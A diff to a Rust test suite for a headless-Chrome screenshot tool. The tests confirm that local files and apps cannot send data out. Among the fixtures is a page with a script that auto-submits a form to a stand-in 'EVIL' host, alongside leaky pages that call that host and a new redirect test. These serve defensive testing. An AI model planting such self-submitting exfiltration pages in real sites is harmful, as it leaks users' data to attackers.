@@ -17,7 +17,7 @@ fn no_chrome() -> bool {
     missing
 }
 
-/// Answers `/` with a page and everything else with "ok", and records every request line.
+/// Answers `/` with a page (or a whole answer, if it starts with `HTTP/1.1`) and everything else with "ok", and records every request line.
 struct Server {
     port: u16,
     seen: Arc<Mutex<Vec<String>>>,
@@ -42,6 +42,10 @@ impl Server {
                     let text = String::from_utf8_lossy(&buf[..n]);
                     let Some(line) = text.lines().next() else { return };
                     log.lock().unwrap().push(line.to_string());
+                    if line.starts_with("GET / ") && page.starts_with("HTTP/1.1 ") {
+                        let _ = c.write_all(page.as_bytes());
+                        return;
+                    }
                     let body = if line.starts_with("GET / ") { page.as_str() } else { "ok" };
                     let _ = write!(
                         c,
@@ -96,7 +100,7 @@ async fn a_file_cannot_send_anything_out() {
     let file = dir.path().join("my report.html");
     std::fs::write(&file, leaky(&evil, udp)).unwrap();
     let shot = take(Page::File(&file)).await.unwrap();
-    assert!(shot.png.starts_with(b"\x89PNG"));
+    assert!(shot.png.unwrap().starts_with(b"\x89PNG"));
     assert_eq!((evil.requests(), packets.load(Ordering::SeqCst)), (vec![], 0));
     assert_eq!(shot.blocked, vec![evil.host()]);
 }
@@ -113,9 +117,7 @@ async fn a_form_cannot_send_anything_out() {
         r#"<form action="http://EVIL/form" id=f></form><script>setTimeout(() => f.submit(), 500)</script>"#;
     std::fs::write(&file, page.replace("EVIL", &evil.host())).unwrap();
     // Chrome sometimes takes no picture of a page that leaves by itself.
-    if let Some(shot) = take(Page::File(&file)).await {
-        assert_eq!(shot.blocked, vec![evil.host()]);
-    }
+    assert_eq!(take(Page::File(&file)).await.unwrap().blocked, vec![evil.host()]);
     assert_eq!(evil.requests(), Vec::<String>::new());
 }
 
@@ -128,7 +130,7 @@ async fn an_app_cannot_send_anything_out() {
     let (udp, packets) = udp_watcher();
     let app = Server::start(leaky(&evil, udp));
     let shot = take(Page::Port(app.port)).await.unwrap();
-    assert!(shot.png.starts_with(b"\x89PNG"));
+    assert!(shot.png.unwrap().starts_with(b"\x89PNG"));
     assert!(app.requests().iter().any(|r| r.starts_with("GET / ")));
     assert_eq!((evil.requests(), packets.load(Ordering::SeqCst)), (vec![], 0));
     assert_eq!(shot.blocked, vec![evil.host()]);
@@ -195,4 +197,33 @@ async fn the_page_policy_alone_stops_requests() {
     let shot = take(Page::Port(app.port)).await.unwrap();
     // Nothing even got as far as our refusing proxy.
     assert_eq!((shot.blocked, evil.requests()), (vec![], vec![]));
+}
+
+fn redirect(to: &str) -> String {
+    format!("HTTP/1.1 302 Found\r\nLocation: {to}\r\nContent-Length: 0\r\nConnection: close\r\n\r\n")
+}
+
+#[tokio::test]
+async fn blocked_sites_are_named_even_without_a_picture() {
+    if no_chrome() {
+        return;
+    }
+    let evil = Server::start(String::new());
+    let app = Server::start(redirect(&format!("http://{}/", evil.host())));
+    let shot = take(Page::Port(app.port)).await.unwrap();
+    assert_eq!((shot.blocked, evil.requests()), (vec![evil.host()], vec![]));
+}
+
+#[tokio::test]
+async fn an_app_may_call_itself_localhost() {
+    if no_chrome() {
+        return;
+    }
+    // The server can't know its port beforehand, so the page sends itself there.
+    let page = r#"<script>if (location.hostname != "localhost") location.hostname = "localhost"</script><h1>Hi</h1>"#;
+    let app = Server::start(page.into());
+    let shot = take(Page::Port(app.port)).await.unwrap();
+    assert_eq!(shot.blocked, Vec::<String>::new());
+    assert!(shot.png.is_some());
+    assert_eq!(app.requests().iter().filter(|r| r.starts_with("GET / ")).count(), 2);
 }
